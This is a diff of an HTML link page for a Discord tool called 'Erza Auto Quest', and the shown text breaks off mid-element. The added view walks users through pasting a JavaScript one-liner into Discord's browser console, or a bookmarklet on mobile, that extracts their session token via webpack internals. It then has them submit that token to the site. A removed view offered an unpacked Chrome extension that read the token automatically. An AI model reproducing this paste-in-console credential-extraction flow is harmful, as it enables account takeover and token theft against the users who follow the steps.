@@ -8,183 +8,206 @@
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Sora:wght@600;700;800&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@500&display=swap" rel="stylesheet">
 <style>
-:root {
-  --bg0: #06030a; --bg1: #0c0710; --bg2: #110a17; --bg3: #170e1f;
-  --line: #251535; --line2: #38204e;
-  --txt: #ede8f5; --txt2: #9b8ab5; --txt3: #56446e;
-  --blurple: #5865f2; --blurple-glow: rgba(88,101,242,.35);
-  --ok: #3ba55d; --err: #ed4245; --warn: #f0a040;
-  color-scheme: dark;
+:root{
+  --bg0:#06030a;--bg1:#0c0710;--bg2:#110a17;--bg3:#170e1f;
+  --line:#251535;--line2:#38204e;
+  --txt:#ede8f5;--txt2:#9b8ab5;--txt3:#56446e;
+  --blurple:#5865f2;--blurple-glow:rgba(88,101,242,.35);
+  --ok:#3ba55d;--err:#ed4245;
+  color-scheme:dark;
 }
 *,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
-html,body{height:100%}
+html{min-height:100%}
 body{
-  min-height:100vh;display:grid;place-items:center;
-  background:radial-gradient(ellipse 70% 50% at 90% 110%,#2d0a2088,transparent),
-             radial-gradient(ellipse 60% 40% at 5% -10%,#0d154088,transparent),var(--bg0);
+  min-height:100vh;
+  display:flex;align-items:flex-start;justify-content:center;
+  background:
+    radial-gradient(ellipse 70% 50% at 90% 110%,#2d0a2088,transparent),
+    radial-gradient(ellipse 60% 40% at 5% -10%,#0d154088,transparent),
+    var(--bg0);
   font-family:Inter,system-ui,sans-serif;color:var(--txt);
   -webkit-font-smoothing:antialiased;
-  padding:max(24px,env(safe-area-inset-top,24px)) max(16px,env(safe-area-inset-right,16px))
-          max(24px,env(safe-area-inset-bottom,24px)) max(16px,env(safe-area-inset-left,16px));
+  padding:max(32px,env(safe-area-inset-top,32px)) max(16px,env(safe-area-inset-right,16px))
+          max(32px,env(safe-area-inset-bottom,32px)) max(16px,env(safe-area-inset-left,16px));
 }
+
+/* fixed background — doesn't clip when card grows */
+body::before{
+  content:'';position:fixed;inset:0;z-index:-1;
+  background:
+    radial-gradient(ellipse 70% 50% at 90% 110%,#2d0a2088,transparent),
+    radial-gradient(ellipse 60% 40% at 5% -10%,#0d154088,transparent),
+    var(--bg0);
+}
+
 .card{
-  width:min(480px,100%);padding:40px 36px 32px;border-radius:24px;
-  background:var(--bg1);border:1px solid var(--line);position:relative;overflow:hidden;
-  opacity:0;transform:translateY(18px);animation:cardIn .5s cubic-bezier(.16,1,.3,1) forwards;
+  width:min(500px,100%);
+  margin:auto; /* centers vertically when content short, top-aligns when tall */
+  padding:40px 36px 32px;border-radius:24px;
+  background:var(--bg1);border:1px solid var(--line);
+  position:relative;overflow:hidden;
+  opacity:0;transform:translateY(18px);
+  animation:cardIn .45s cubic-bezier(.16,1,.3,1) forwards;
 }
 @keyframes cardIn{to{opacity:1;transform:translateY(0)}}
-.card::before{content:'';position:absolute;inset:0;pointer-events:none;
-  background:radial-gradient(ellipse 60% 40% at 100% 0%,rgba(88,101,242,.1),transparent),
-             radial-gradient(ellipse 50% 50% at 0% 100%,rgba(130,40,200,.08),transparent)}
+.card::before{
+  content:'';position:absolute;inset:0;pointer-events:none;
+  background:
+    radial-gradient(ellipse 60% 40% at 100% 0%,rgba(88,101,242,.1),transparent),
+    radial-gradient(ellipse 50% 50% at 0% 100%,rgba(130,40,200,.08),transparent);
+}
 
+/* logo */
 .logo-row{display:flex;align-items:center;gap:10px;margin-bottom:32px}
-.logo-mark{width:36px;height:36px;border-radius:10px;background:linear-gradient(135deg,var(--blurple),#7b5cf0);
-  display:grid;place-items:center;flex-shrink:0;box-shadow:0 4px 16px var(--blurple-glow)}
+.logo-mark{
+  width:36px;height:36px;border-radius:10px;
+  background:linear-gradient(135deg,var(--blurple),#7b5cf0);
+  display:grid;place-items:center;flex-shrink:0;
+  box-shadow:0 4px 16px var(--blurple-glow);
+}
 .logo-name{font-family:Sora,sans-serif;font-size:15px;font-weight:700}
 .logo-tag{margin-left:auto;font-size:11px;font-weight:600;color:var(--txt3);letter-spacing:.06em;text-transform:uppercase}
 
 h1{font-family:Sora,sans-serif;font-size:22px;font-weight:800;letter-spacing:-.025em;margin-bottom:6px;line-height:1.2}
-.sub{font-size:13.5px;color:var(--txt2);line-height:1.6;margin-bottom:28px}
+.sub{font-size:13.5px;color:var(--txt2);line-height:1.6;margin-bottom:24px}
 
-.badge{display:inline-flex;align-items:center;gap:7px;padding:5px 11px;border-radius:99px;
-  font-size:11.5px;font-weight:600;letter-spacing:.04em;margin-bottom:20px;
-  background:rgba(59,165,93,.1);border:1px solid rgba(59,165,93,.3);color:var(--ok)}
-.pulse{width:6px;height:6px;border-radius:50%;background:var(--ok);animation:pulse 2s infinite}
-@keyframes pulse{0%{box-shadow:0 0 0 0 rgba(59,165,93,.6)}70%{box-shadow:0 0 0 7px rgba(59,165,93,0)}100%{box-shadow:0 0 0 0 rgba(59,165,93,0)}}
+/* step cards */
+.steps{display:flex;flex-direction:column;gap:8px;margin-bottom:20px}
+.step{
+  display:flex;gap:14px;align-items:flex-start;
+  padding:14px 16px;border-radius:13px;
+  border:1px solid var(--line);background:var(--bg0);
+  transition:border-color .25s,background .25s;
+}
+.step.active{border-color:var(--blurple);background:rgba(88,101,242,.06)}
+.step-n{
+  width:24px;height:24px;border-radius:50%;flex-shrink:0;margin-top:1px;
+  background:var(--line2);color:var(--txt3);
+  display:grid;place-items:center;font-size:11px;font-weight:700;
+  transition:background .25s,color .25s;
+}
+.step.active .step-n{background:var(--blurple);color:#fff}
+.step-body{flex:1;min-width:0}
+.step-title{font-size:13px;font-weight:600;color:var(--txt);margin-bottom:3px}
+.step-desc{font-size:12px;color:var(--txt2);line-height:1.6}
+.step-desc a{color:var(--blurple);text-decoration:none}
+.step-desc a:hover{text-decoration:underline}
 
-.btn{position:relative;display:flex;align-items:center;justify-content:center;gap:10px;
+/* code block */
+.code-wrap{
+  position:relative;margin-top:9px;
+  background:var(--bg3);border:1px solid var(--line2);border-radius:10px;
+  overflow:hidden;
+}
+.code-wrap pre{
+  font-family:'JetBrains Mono',monospace;font-size:10.5px;color:#c9b8e8;
+  line-height:1.6;padding:11px 52px 11px 14px;
+  white-space:pre-wrap;word-break:break-all;
+}
+.copy-btn{
+  position:absolute;top:8px;right:8px;
+  padding:4px 11px;border-radius:7px;
+  border:1px solid var(--line2);background:var(--bg2);
+  color:var(--txt2);font-size:11px;font-weight:600;
+  cursor:pointer;font-family:Inter,sans-serif;
+  transition:all .15s;white-space:nowrap;
+}
+.copy-btn:hover{border-color:var(--blurple);color:var(--txt)}
+.copy-btn.ok{border-color:var(--ok);color:var(--ok)}
+
+/* platform toggle */
+.plat-row{display:flex;gap:6px;margin-bottom:16px}
+.plat-btn{
+  flex:1;padding:9px 10px;border-radius:10px;border:1px solid var(--line);
+  background:var(--bg0);color:var(--txt3);
+  font-family:Inter,sans-serif;font-size:12.5px;font-weight:600;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:7px;
+  transition:all .18s;
+}
+.plat-btn.active{border-color:var(--blurple);background:rgba(88,101,242,.09);color:var(--txt)}
+
+/* token input */
+.input-wrap{margin-bottom:14px}
+.input-label{display:flex;justify-content:space-between;align-items:center;margin-bottom:7px}
+.input-label span{font-size:12px;font-weight:600;color:var(--txt2)}
+.input-hint{font-size:11px;color:var(--txt3);transition:color .2s}
+.input-hint.ok{color:var(--ok)}
+.input-hint.bad{color:var(--err)}
+.token-input{
+  width:100%;padding:12px 14px;border-radius:11px;
+  border:1.5px solid var(--line2);background:var(--bg0);
+  color:var(--txt);font-family:'JetBrains Mono',monospace;font-size:12.5px;
+  outline:none;transition:border-color .2s,box-shadow .2s;
+}
+.token-input:focus{border-color:var(--blurple);box-shadow:0 0 0 3px rgba(88,101,242,.15)}
+.token-input.invalid{border-color:var(--err);box-shadow:0 0 0 3px rgba(237,66,69,.12)}
+.token-input.valid{border-color:var(--ok)}
+.token-input::placeholder{color:var(--txt3)}
+
+/* submit button */
+.btn{
+  position:relative;display:flex;align-items:center;justify-content:center;gap:10px;
   width:100%;padding:15px 24px;border-radius:13px;border:none;cursor:pointer;
   background:linear-gradient(135deg,var(--blurple) 0%,#7b5cf0 100%);
   color:#fff;font-family:Inter,sans-serif;font-weight:700;font-size:15px;
   box-shadow:0 4px 28px var(--blurple-glow);
   transition:transform .18s,box-shadow .18s,opacity .18s;overflow:hidden;
-  animation:breath 3s ease-in-out infinite}
-@keyframes breath{0%,100%{box-shadow:0 4px 28px var(--blurple-glow)}50%{box-shadow:0 4px 44px rgba(88,101,242,.55)}}
+  animation:breath 3s ease-in-out infinite;
+}
+@keyframes breath{
+  0%,100%{box-shadow:0 4px 28px var(--blurple-glow)}
+  50%{box-shadow:0 4px 44px rgba(88,101,242,.55)}
+}
 .btn::after{content:'';position:absolute;inset:0;background:linear-gradient(135deg,rgba(255,255,255,.12),transparent);pointer-events:none}
 .btn:hover{transform:translateY(-2px);box-shadow:0 8px 36px rgba(88,101,242,.55);animation:none}
 .btn:active{transform:scale(.98);animation:none}
 .btn:disabled{opacity:.4;cursor:not-allowed;transform:none;animation:none}
 
-.btn-sec{display:flex;align-items:center;justify-content:center;gap:8px;
-  width:100%;padding:13px 24px;border-radius:13px;
-  border:1px solid var(--line2);background:var(--bg2);
-  color:var(--txt2);font-family:Inter,sans-serif;font-weight:600;font-size:14px;
-  cursor:pointer;transition:all .18s;margin-top:12px;text-decoration:none}
-.btn-sec:hover{border-color:var(--blurple);color:var(--txt);background:rgba(88,101,242,.08)}
-
-/* tabs */
-.tabs{display:flex;gap:4px;margin-bottom:20px;background:var(--bg0);padding:4px;border-radius:12px;border:1px solid var(--line)}
-.tab{flex:1;padding:9px 12px;border-radius:9px;border:none;background:transparent;
-  color:var(--txt3);font-family:Inter,sans-serif;font-size:12.5px;font-weight:600;cursor:pointer;transition:all .18s}
-.tab.active{background:var(--bg3);color:var(--txt);border:1px solid var(--line2)}
-
-/* steps */
-.steps{display:none;flex-direction:column;gap:6px;margin-top:16px}
-.steps.show{display:flex}
-.step{display:flex;align-items:center;gap:12px;padding:11px 14px;border-radius:11px;
-  border:1px solid var(--line);background:var(--bg0);transition:border-color .3s,background .3s}
-.step.active{border-color:var(--blurple);background:rgba(88,101,242,.07)}
-.step.done{border-color:var(--ok);background:rgba(59,165,93,.06)}
-.step-num{width:22px;height:22px;border-radius:50%;background:var(--line2);color:var(--txt3);
-  font-size:11px;font-weight:700;display:grid;place-items:center;flex-shrink:0;transition:background .3s,color .3s}
-.step.active .step-num{background:var(--blurple);color:#fff}
-.step.done   .step-num{background:var(--ok);color:#fff}
-.step-label{font-size:13px;color:var(--txt2);transition:color .3s}
-.step.active .step-label,.step.done .step-label{color:var(--txt)}
-
-/* status card */
-.status{margin-top:16px;border-radius:13px;padding:14px 16px;
-  display:none;align-items:center;gap:13px;
-  border:1px solid var(--line2);background:var(--bg0)}
+/* status */
+.status{
+  display:none;margin-top:14px;padding:14px 16px;border-radius:13px;
+  align-items:center;gap:13px;
+  border:1px solid var(--line2);background:var(--bg0);
+}
 .status.show{display:flex;animation:fadeUp .3s cubic-bezier(.16,1,.3,1)}
 @keyframes fadeUp{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:translateY(0)}}
 .status.ok{border-color:var(--ok);background:rgba(59,165,93,.05)}
 .status.bad{border-color:var(--err);background:rgba(237,66,69,.05)}
 .status.wait{border-color:var(--blurple);background:rgba(88,101,242,.05)}
-.spinner{width:20px;height:20px;flex-shrink:0;border-radius:50%;border:2.5px solid var(--line2);border-top-color:var(--blurple);animation:spin .75s linear infinite}
+.spinner{width:20px;height:20px;flex-shrink:0;border-radius:50%;border:2.5px solid var(--line2);border-top-color:var(--blurple);animation:spin .7s linear infinite}
 @keyframes spin{to{transform:rotate(360deg)}}
-.ico-ok{width:20px;height:20px;border-radius:50%;background:var(--ok);display:grid;place-items:center;color:#fff;font-size:12px;font-weight:800;flex-shrink:0}
-.ico-bad{width:20px;height:20px;border-radius:50%;background:var(--err);display:grid;place-items:center;color:#fff;font-size:12px;font-weight:800;flex-shrink:0}
+.ico{width:20px;height:20px;border-radius:50%;display:grid;place-items:center;color:#fff;font-size:12px;font-weight:800;flex-shrink:0}
+.ico.ok{background:var(--ok)}.ico.bad{background:var(--err)}
 .status-body{flex:1;min-width:0}
 .status-title{font-size:13.5px;font-weight:600;color:var(--txt);margin-bottom:2px}
 .status-desc{font-size:12px;color:var(--txt2);line-height:1.5}
 
-/* install card */
-.install-card{border-radius:16px;border:1px solid var(--line2);background:var(--bg2);overflow:hidden;margin-bottom:24px}
-.install-top{padding:20px 20px 16px;display:flex;align-items:flex-start;gap:14px}
-.install-icon{width:44px;height:44px;border-radius:12px;background:linear-gradient(135deg,var(--blurple),#7b5cf0);
-  display:grid;place-items:center;flex-shrink:0;box-shadow:0 4px 16px var(--blurple-glow)}
-.install-text h2{font-family:Sora,sans-serif;font-size:14px;font-weight:700;margin-bottom:4px}
-.install-text p{font-size:12px;color:var(--txt2);line-height:1.5}
-.install-steps{padding:0 20px 20px;display:flex;flex-direction:column;gap:8px}
-.install-step{display:flex;align-items:flex-start;gap:10px;font-size:12.5px;color:var(--txt2);line-height:1.5}
-.install-step-num{width:18px;height:18px;border-radius:50%;background:var(--blurple);color:#fff;
-  font-size:9px;font-weight:700;display:grid;place-items:center;flex-shrink:0;margin-top:1px}
-.install-step b{color:var(--txt)}
-kbd{display:inline-block;padding:1px 5px;border-radius:4px;background:var(--bg3);
-  border:1px solid var(--line2);font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--txt)}
+/* user pill on success */
+.user-pill{
+  display:flex;align-items:center;gap:12px;
+  padding:13px 16px;border-radius:13px;
+  border:1px solid rgba(59,165,93,.35);background:rgba(59,165,93,.06);
+  margin-top:14px;animation:fadeUp .4s cubic-bezier(.16,1,.3,1);
+}
+.user-av{width:36px;height:36px;border-radius:50%;object-fit:cover;border:2px solid rgba(59,165,93,.4);flex-shrink:0}
+.user-av-fb{width:36px;height:36px;border-radius:50%;background:linear-gradient(135deg,var(--blurple),#7b5cf0);display:grid;place-items:center;color:#fff;font-weight:700;font-size:14px;flex-shrink:0}
+.user-info .user-name{font-size:13.5px;font-weight:600;color:var(--txt)}
+.user-info .user-linked{font-size:11.5px;color:var(--ok);margin-top:2px}
 
-/* manual token section */
-.plat-toggle{display:flex;gap:4px;margin-bottom:18px;background:var(--bg0);padding:4px;border-radius:12px;border:1px solid var(--line)}
-.plat-btn{flex:1;padding:9px 10px;border-radius:9px;border:none;background:transparent;
-  color:var(--txt3);font-family:Inter,sans-serif;font-size:12.5px;font-weight:600;cursor:pointer;
-  transition:all .18s;display:flex;align-items:center;justify-content:center;gap:6px}
-.plat-btn.active{background:var(--bg3);color:var(--txt);border:1px solid var(--line2)}
-.tut-steps{display:flex;flex-direction:column;gap:8px;margin-bottom:16px}
-.tut-step{display:flex;gap:12px;align-items:flex-start;padding:12px 14px;border-radius:11px;
-  border:1px solid var(--line);background:var(--bg0)}
-.tut-num{width:22px;height:22px;border-radius:50%;background:var(--blurple);color:#fff;
-  font-size:10px;font-weight:800;display:grid;place-items:center;flex-shrink:0;margin-top:1px}
-.tut-body{flex:1;min-width:0}
-.tut-title{font-size:12.5px;font-weight:600;color:var(--txt);margin-bottom:3px}
-.tut-desc{font-size:11.5px;color:var(--txt2);line-height:1.5}
-.tut-desc a{color:var(--blurple);text-decoration:none}
-.tut-desc a:hover{text-decoration:underline}
-.code-block{position:relative;background:var(--bg0);border:1px solid var(--line2);border-radius:10px;
-  padding:11px 14px;overflow:hidden;margin-top:7px}
-.code-block pre{font-family:'JetBrains Mono',monospace;font-size:10.5px;color:#c9b8e8;
-  white-space:pre-wrap;word-break:break-all;line-height:1.6;padding-right:52px}
-.copy-btn{position:absolute;top:8px;right:8px;padding:4px 10px;border-radius:7px;border:1px solid var(--line2);
-  background:var(--bg2);color:var(--txt2);font-size:11px;font-weight:600;cursor:pointer;
-  font-family:Inter,sans-serif;transition:all .18s;white-space:nowrap}
-.copy-btn:hover{border-color:var(--blurple);color:var(--txt)}
-.copy-btn.copied{border-color:var(--ok);color:var(--ok)}
-.warning-box{padding:10px 13px;border-radius:10px;background:rgba(250,166,26,.07);
-  border:1px solid rgba(250,166,26,.25);color:#e8b96a;font-size:11.5px;line-height:1.5;margin-bottom:14px}
-.token-input-wrap{margin-bottom:14px}
-.token-label{font-size:12px;font-weight:600;color:var(--txt2);margin-bottom:6px;display:block}
-.token-input{width:100%;padding:11px 14px;border-radius:11px;border:1px solid var(--line2);
-  background:var(--bg0);color:var(--txt);font-family:'JetBrains Mono',monospace;font-size:12px;
-  outline:none;transition:border-color .2s}
-.token-input:focus{border-color:var(--blurple)}
-.token-input.invalid{border-color:var(--err);background:rgba(237,66,69,.04)}
-.token-input::placeholder{color:var(--txt3)}
+/* redirect bar */
+.redir-bar{margin-top:12px;height:3px;border-radius:99px;background:var(--line2);overflow:hidden}
+.redir-fill{height:100%;background:var(--ok);border-radius:99px;width:0;transition:width linear}
+.redir-note{font-size:11.5px;color:var(--txt3);text-align:center;margin-top:7px}
 
-.err-box{padding:14px 16px;border-radius:11px;background:rgba(237,66,69,.07);
-  border:1px solid rgba(237,66,69,.3);color:#f08080;font-size:13px;line-height:1.6}
-.err-box code{background:rgba(237,66,69,.12);padding:1px 5px;border-radius:4px;
-  font-family:'JetBrains Mono',monospace;font-size:11px;color:#ffaaaa}
+/* error box (no state) */
+.err-box{padding:14px 16px;border-radius:11px;background:rgba(237,66,69,.07);border:1px solid rgba(237,66,69,.3);color:#f08080;font-size:13px;line-height:1.6}
+.err-box code{background:rgba(237,66,69,.12);padding:1px 5px;border-radius:4px;font-family:'JetBrains Mono',monospace;font-size:11px;color:#ffaaaa}
 
-/* success state — user pill */
-.user-pill{display:flex;align-items:center;gap:11px;padding:13px 16px;
-  border-radius:13px;border:1px solid rgba(59,165,93,.35);background:rgba(59,165,93,.06);
-  margin-bottom:16px;animation:fadeUp .4s cubic-bezier(.16,1,.3,1)}
-.user-avatar{width:36px;height:36px;border-radius:50%;object-fit:cover;
-  border:2px solid rgba(59,165,93,.4);flex-shrink:0}
-.user-avatar-fallback{width:36px;height:36px;border-radius:50%;
-  background:linear-gradient(135deg,var(--blurple),#7b5cf0);
-  display:grid;place-items:center;color:#fff;font-weight:700;font-size:14px;flex-shrink:0}
-.user-info{flex:1;min-width:0}
-.user-name{font-size:13.5px;font-weight:600;color:var(--txt)}
-.user-linked{font-size:11.5px;color:var(--ok);margin-top:2px}
-
-/* redirect countdown */
-.redirect-bar{margin-top:12px;height:3px;border-radius:99px;background:var(--line2);overflow:hidden}
-.redirect-fill{height:100%;background:var(--ok);border-radius:99px;
-  transition:width linear;width:0%}
-.redirect-note{font-size:11.5px;color:var(--txt3);margin-top:8px;text-align:center}
+kbd{display:inline-block;padding:1px 5px;border-radius:4px;background:var(--bg3);border:1px solid var(--line2);font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--txt)}
 
 .foot{margin-top:24px;font-size:11px;color:var(--txt3);text-align:center}
+
+@media(max-width:420px){.card{padding:28px 20px 24px}}
 </style>
 </head>
 <body>
@@ -199,210 +222,130 @@ kbd{display:inline-block;padding:1px 5px;border-radius:4px;background:var(--bg3)
     <div class="err-box">No link session found. Go back to Discord and run <code>/link</code> again.</div>
   </div>
 
-  <!-- EXTENSION DETECTED -->
-  <div id="v-ext" style="display:none">
+  <!-- MAIN LINK VIEW -->
+  <div id="v-link" style="display:none">
     <div class="logo-row">
       <div class="logo-mark"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z"/></svg></div>
       <span class="logo-name">Erza Auto Quest</span>
       <span class="logo-tag">Link</span>
     </div>
-    <div class="badge"><div class="pulse"></div>Extension Active</div>
+
     <h1>Link Your Account</h1>
-    <p class="sub">Extension detected — click below and you're done.</p>
+    <p class="sub">Paste your Discord token below — takes under a minute.</p>
 
-    <button class="btn" id="extBtn" type="button">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057c.002.022.015.043.03.054a19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994a.076.076 0 0 0-.041-.106 13.11 13.11 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z"/></svg>
-      Link Discord Account
-    </button>
-
-    <div class="steps" id="ext-steps">
-      <div class="step" id="es1"><div class="step-num">1</div><div class="step-label">Opening Discord</div></div>
-      <div class="step" id="es2"><div class="step-num">2</div><div class="step-label">Reading session token</div></div>
-      <div class="step" id="es3"><div class="step-num">3</div><div class="step-label">Linking account</div></div>
+    <!-- platform toggle -->
+    <div class="plat-row">
+      <button class="plat-btn active" id="platPC" type="button">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="3" width="20" height="14" rx="2"/><line x1="8" y1="21" x2="16" y2="21"/><line x1="12" y1="17" x2="12" y2="21"/></svg>
+        PC
+      </button>
+      <button class="plat-btn" id="platMobile" type="button">
+        <svg width="11" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
+        Mobile
+      </button>
     </div>
 
-    <div class="status" id="ext-status">
-      <div id="ext-ico"><div class="spinner"></div></div>
+    <!-- PC STEPS -->
+    <div id="tutPC">
+      <div class="steps">
+        <div class="step active">
+          <div class="step-n">1</div>
+          <div class="step-body">
+            <div class="step-title">Open Discord in your browser</div>
+            <div class="step-desc">Go to <a href="https://discord.com/app" target="_blank" rel="noopener">discord.com/app</a> and log in if needed.</div>
+          </div>
+        </div>
+        <div class="step">
+          <div class="step-n">2</div>
+          <div class="step-body">
+            <div class="step-title">Open the Console</div>
+            <div class="step-desc">Press <kbd>F12</kbd> → click the <strong>Console</strong> tab. On Mac: <kbd>Cmd+Option+I</kbd></div>
+          </div>
+        </div>
+        <div class="step">
+          <div class="step-n">3</div>
+          <div class="step-body">
+            <div class="step-title">Copy this, paste in Console, hit Enter</div>
+            <div class="step-desc">Your token will print in the console — copy it.
+              <div class="code-wrap">
+                <pre id="codePC">(webpackChunkdiscord_app.push([['_'],{},r=&gt;m=r]),webpackChunkdiscord_app.pop(),Object.values(m.c).find(x=&gt;x?.exports?.default?.getToken?.()).exports.default.getToken())</pre>
+                <button class="copy-btn" id="copyPC" type="button">Copy</button>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="step">
+          <div class="step-n">4</div>
+          <div class="step-body">
+            <div class="step-title">Paste it below</div>
+            <div class="step-desc">Come back to this page, paste the token in the field below, hit <strong>Link Account</strong>.</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- MOBILE STEPS -->
+    <div id="tutMobile" style="display:none">
+      <div class="steps">
+        <div class="step active">
+          <div class="step-n">1</div>
+          <div class="step-body">
+            <div class="step-title">Copy this bookmarklet code</div>
+            <div class="step-desc">Tap <strong>Copy</strong> — this is a special snippet that extracts your token when you run it on Discord.
+              <div class="code-wrap">
+                <pre id="codeMobile">javascript:(function(){var r={};webpackChunkdiscord_app.push([['_'],{},function(x){r=x}]);webpackChunkdiscord_app.pop();var t=Object.values(r.c).map(function(m){try{return m&&m.exports&&m.exports.default&&m.exports.default.getToken&&m.exports.default.getToken()}catch(e){}}).filter(Boolean)[0];prompt('Copy your token:',t||'not found');})()</pre>
+                <button class="copy-btn" id="copyMobile" type="button">Copy</button>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="step">
+          <div class="step-n">2</div>
+          <div class="step-body">
+            <div class="step-title">Save it as a bookmark</div>
+            <div class="step-desc">
+              <strong>Safari:</strong> Bookmark any page → long-press it → Edit → replace the URL with the copied code.<br><br>
+              <strong>Chrome:</strong> Bookmark any page → open Bookmarks → Edit → replace the URL with the copied code.
+            </div>
+          </div>
+        </div>
+        <div class="step">
+          <div class="step-n">3</div>
+          <div class="step-body">
+            <div class="step-title">Open Discord in your browser and tap the bookmark</div>
+            <div class="step-desc">Go to <a href="https://discord.com/app" target="_blank" rel="noopener">discord.com/app</a> (browser, not the app). Tap your new bookmark — a popup shows your token. Copy it.</div>
+          </div>
+        </div>
+        <div class="step">
+          <div class="step-n">4</div>
+          <div class="step-body">
+            <div class="step-title">Come back here and paste it below</div>
+            <div class="step-desc">Paste in the field below and tap <strong>Link Account</strong>.</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- input -->
+    <div class="input-wrap">
+      <div class="input-label">
+        <span>Your Discord token</span>
+        <span class="input-hint" id="tokenHint"></span>
+      </div>
+      <input class="token-input" id="tokenInput" type="password"
+        placeholder="Paste token here..." autocomplete="off" spellcheck="false">
+    </div>
+
+    <button class="btn" id="linkBtn" type="button">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/></svg>
+      Link Account
+    </button>
+
+    <div class="status" id="linkStatus">
+      <div id="statusIco"><div class="spinner"></div></div>
       <div class="status-body">
-        <div class="status-title" id="ext-title">Working...</div>
-        <div class="status-desc"  id="ext-desc"></div>
-      </div>
-    </div>
-
-    <button class="btn-sec" id="extSwitchManual" type="button" style="margin-top:16px">
-      Having trouble? Paste token manually instead
-    </button>
-  </div>
-
-  <!-- NO EXTENSION — INSTALL PROMPT + MANUAL TAB -->
-  <div id="v-noext" style="display:none">
-    <div class="logo-row">
-      <div class="logo-mark"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z"/></svg></div>
-      <span class="logo-name">Erza Auto Quest</span>
-      <span class="logo-tag">Link</span>
-    </div>
-
-    <h1>Link Your Account</h1>
-    <p class="sub" style="margin-bottom:16px">Choose how you want to link.</p>
-
-    <div class="tabs">
-      <button class="tab active" id="tabExt" type="button">Extension</button>
-      <button class="tab" id="tabManual" type="button">Paste Token</button>
-    </div>
-
-    <!-- extension install panel -->
-    <div id="panelExt">
-      <div class="install-card">
-        <div class="install-top">
-          <div class="install-icon">
-            <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
-          </div>
-          <div class="install-text">
-            <h2>Erza Chrome Extension</h2>
-            <p>Free · ~5KB · Developer mode install · No store needed</p>
-          </div>
-        </div>
-        <div class="install-steps">
-          <div class="install-step"><div class="install-step-num">1</div><span>Click <b>Download Extension</b> below — saves a <b>.zip</b> file</span></div>
-          <div class="install-step"><div class="install-step-num">2</div><span>Open Chrome → go to <b>chrome://extensions</b></span></div>
-          <div class="install-step"><div class="install-step-num">3</div><span>Turn on <b>Developer mode</b> (top-right toggle)</span></div>
-          <div class="install-step"><div class="install-step-num">4</div><span>Unzip the file, then click <b>Load unpacked</b> → select the unzipped folder</span></div>
-          <div class="install-step"><div class="install-step-num">5</div><span>Come back here and <b>refresh this page</b> → extension auto-detected</span></div>
-        </div>
-      </div>
-
-      <a class="btn" href="/erza-extension.zip" download id="dlBtn">
-        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
-        Download Extension (.zip)
-      </a>
-
-      <button class="btn-sec" id="refreshBtn" type="button">
-        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><polyline points="23 4 23 10 17 10"/><path d="M20.49 15a9 9 0 1 1-2.12-9.36L23 10"/></svg>
-        I installed it — refresh &amp; detect
-      </button>
-    </div>
-
-    <!-- manual token panel -->
-    <div id="panelManual" style="display:none">
-
-      <div class="plat-toggle">
-        <button class="plat-btn active" id="platDesktop" type="button">
